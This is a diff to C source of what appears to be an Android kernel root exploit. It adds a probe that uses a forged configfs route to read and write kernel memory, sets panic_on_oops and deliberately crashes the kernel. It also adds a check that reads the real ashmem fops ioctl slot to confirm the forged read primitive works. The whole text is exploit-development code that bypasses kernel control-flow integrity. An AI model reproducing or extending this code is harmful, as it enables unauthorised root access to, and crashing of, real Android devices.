@@ -352,6 +352,52 @@ int install_child_root(int fd) {
   return install_pipe_physrw(fd) && install_android_root(fd);
 }
 
+#if defined(PANIC_ON_OOPS)
+static int panic_debug_enabled(void) {
+  if (getenv("GHOSTLOCK_PANIC_DEBUG")) {
+    return 1;
+  }
+  return access("/data/local/tmp/ghostlock-panic-debug", F_OK) == 0;
+}
+
+static void run_panic_debug_probe(int fd) {
+  const uintptr_t target = canon_addr(PANIC_ON_OOPS);
+  uint32_t armed = 0;
+  const uint32_t one = 1;
+  ssize_t rd = configfs_read_once(fd, target, &armed, sizeof(armed));
+  if (rd != (ssize_t)sizeof(armed)) {
+    pr_warning("panic debug read panic_on_oops ret=%zd errno=%d\n",
+               rd, errno);
+    return;
+  }
+  pr_info("panic debug panic_on_oops=%u target=%016zx\n",
+          armed, target);
+  if (armed != 1) {
+    ssize_t wr = configfs_write_once(fd, target, &one, sizeof(one));
+    memset(&armed, 0, sizeof(armed));
+    rd = configfs_read_once(fd, target, &armed, sizeof(armed));
+    if (wr != (ssize_t)sizeof(one) || armed != 1) {
+      pr_warning("panic debug arm failed wr=%zd rd=%zd value=%u errno=%d\n",
+                 wr, rd, armed, errno);
+      return;
+    }
+  }
+  fflush(NULL);
+  pr_info("panic debug armed: faulting an unmapped kernel read next; "
+          "expect an oops + panic\n");
+  pr_info("panic debug after reboot capture /data/bbkpanic/exp_*.txt "
+          "and the exploit log\n");
+  fflush(NULL);
+  char scratch[sizeof(uint64_t)];
+  ssize_t bad = configfs_panic_probe_read(fd, scratch, sizeof(scratch));
+  /* Only reachable when the fault did not land (source happened to be
+   * mapped); keep the run alive either way. */
+  pr_info("panic debug probe survived ret=%zd errno=%d; continuing\n",
+          bad, errno);
+  fflush(NULL);
+}
+#endif
+
 int try_cfi_stage(void) {
   cfi_attempts++;
   int fd = open_ashmem_device();
@@ -379,8 +425,30 @@ int try_cfi_stage(void) {
     fops_before = pre_fops;
     cfi_last_step = 4;
     cfi_last_errno = errno;
+    /* Route liveness oracle: read the REAL ashmem fops table's ioctl slot
+     * (ashmem_ioctl.cfi_jt, a known nonzero value).  A correct readback
+     * proves the forged configfs read route works and isolates the failure
+     * to the write path; a zero means the forged fops never engaged. */
+    uint64_t canon_ioctl = 0;
+    ssize_t canon_rb = configfs_read_once(
+        fd, canon_addr(ASHMEM_FOPS) + FOPS_IOCTL_OFF,
+        &canon_ioctl, sizeof(canon_ioctl));
+    pr_info("cfi route probe real ioctl=%016llx want=%016llx ret=%zd "
+            "match=%d errno=%d\n",
+            (unsigned long long)canon_ioctl,
+            (unsigned long long)canon_addr(ASHMEM_IOCTL_CFI_JT),
+            canon_rb,
+            canon_rb == (ssize_t)sizeof(canon_ioctl) &&
+                canon_ioctl == canon_addr(ASHMEM_IOCTL_CFI_JT),
+            errno);
     goto fail;
   }
+
+#if defined(PANIC_ON_OOPS)
+  if (panic_debug_enabled()) {
+    run_panic_debug_probe(fd);
+  }
+#endif
 
   if (!audit_fake_fops_table(fd)) {
     cfi_last_step = 12;
